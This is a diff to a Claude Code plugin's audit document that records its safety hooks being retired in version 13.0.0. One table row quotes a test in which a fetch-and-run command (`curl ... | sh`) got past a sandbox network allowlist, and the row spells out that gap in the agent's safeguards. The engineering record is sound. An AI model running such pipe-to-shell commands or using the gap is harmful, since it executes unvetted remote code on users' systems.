@@ -1,7 +1,7 @@
 ---
 
-> The audit decisions below are dated. Check `src/hooks/hooks.json` for the current ork-guards registrations.
-> Since 13.0.0 ork itself ships no hooks.
+> The audit decisions below are dated history. Since 13.0.0 OrchestKit ships no hooks and no guards,
+> so a row that says KEEP no longer describes shipped code.
 
 title: "CC-Native-First (Don't Drift From Claude Code)"
 impact: HIGH
@@ -109,7 +109,7 @@ carry a written `KEEP` justification.
 | `pretool/bash/compound-command-validator` | CC decomposes compound commands per segment (nine-release fix trail, latest 2.1.251) | 🔴 **DELETE**: Shadow of CC's own decomposition. |
 | `pretool/bash/agent-browser-safety` | `sandbox.network.allowedDomains/deniedDomains` (OS-enforced, measured 403 + violations block) | 🔴 **DELETE**: robots/rate-limit opinion retires with it; loss accepted. |
 | `network-egress-guard` ASK tier | sandbox network policy | 🔴 **DELETE**: already stood down behind an enforced sandbox (#3808); the tier goes entirely, the vehicle writes the allowlist. |
-| `network-egress-guard` DENY tier | none | 🟢 **KEEP in ork-guards, measured 2026-09-06** (#3877 step 3, CC 2.1.263, headless arm): judges executing fetched bytes (`curl \| sh`); no network policy sees that. With `example.com` allowlisted and ork disabled, `curl https://example.com/nonexistent.sh \| sh` ran with no prompt, no denial and no `<sandbox_violations>` block; the bytes reached `sh`. The sandbox decides which hosts, never what happens to the bytes. Transcript below. |
+| `network-egress-guard` DENY tier | none | 🔴 **REMOVED in 13.0.0 with every other hook; nothing replaces it.** It was kept on 2026-09-06 because of this measurement (#3877 step 3, CC 2.1.263, headless arm): judges executing fetched bytes (`curl \| sh`); no network policy sees that. With `example.com` allowlisted and ork disabled, `curl https://example.com/nonexistent.sh \| sh` ran with no prompt, no denial and no `<sandbox_violations>` block; the bytes reached `sh`. The sandbox decides which hosts, never what happens to the bytes. Transcript below. |
 | `pretool/cron-guard` | `deny: ["CronCreate"]` in the CI settings scope | 🔴 **DELETE**. |
 | `pretool/bash/pre-commit-quality-runner` | `bin/git-hooks/pre-commit` | 🔴 **DELETE, rehomed**: the repo already ships git hooks. |
 | `write-edit/file-guard` (both halves) | Operator permission rules | **DELETED**. Setup offers operator-scope `Read()` and `Edit()` deny rules. `Edit()` covers writes too. The separate `Write()` rules were removed in #3855. |
@@ -117,7 +117,7 @@ carry a written `KEEP` justification.
 | `pretool/bash/git-validator` | `Bash(git push --force*)` deny rules + origin branch protection | 🔴 **DELETE**: loss accepted, a rule cannot read the current branch. |
 | `pretool/bash/dangerous-command-blocker` | operator-scope `Bash()` deny rules (payload carries all expressible patterns) | 🔴 **DELETE**: loss accepted, quote/heredoc scan views and the 3 SQL substrings are inexpressible as rules. |
 | `agent/restrict-bash`, `task/team-size-gate` | agent `tools:` frontmatter + the `--restricted` CI lane (#3799) | 🔴 **DELETE**: loss accepted, deny-by-default allowlisting and the spawn counter go. |
-| `posttool/content-secret-scanner`, `context-file-budget-guard`, MCP config validators, `elicitation-guard`, Stop tier, `fable-spend-consent` + `model-cost-advisor`, M140 goal trio, notification path, session spine | none matches written bytes / budgets / consent / OS notification / FK spine | **KEEP** only `elicitation-guard`, in ork-guards. It checks MCP form fields for requests for secrets. The other mechanisms in this row retired. The current secret checks are separate from the retired scanner. |
+| `posttool/content-secret-scanner`, `context-file-budget-guard`, MCP config validators, `elicitation-guard`, Stop tier, `fable-spend-consent` + `model-cost-advisor`, M140 goal trio, notification path, session spine | none matches written bytes / budgets / consent / OS notification / FK spine | **REMOVED**. `elicitation-guard` stayed until 13.0.0, which removed every hook. |
 
 ### The 2026-09-06 containment probe (#3877 step 3, measured)
 
@@ -172,5 +172,5 @@ from the audited file alone.
 - Re-audited + adversarially verified: 2026-06-05 (#2217)
 - Pairs with: `shared/rules/cc-support-policy.md`
 - Notification migration #1847: closed won't-do (terminalSequence would degrade)
-- Version matrix: `src/hooks/src/lib/cc-version-matrix.ts` (THIN shipped #2229 — now 2 stamped constants)
+- Version matrix: `scripts/lib/cc-version-matrix.ts` (THIN shipped #2229, now 2 stamped constants)
 - The 2026-06-17 pass (CC 2.1.177 to 2.1.179) reviewed `Tool(param:value)` and MCP `disallowedTools`. Neither led to a deletion at the time.
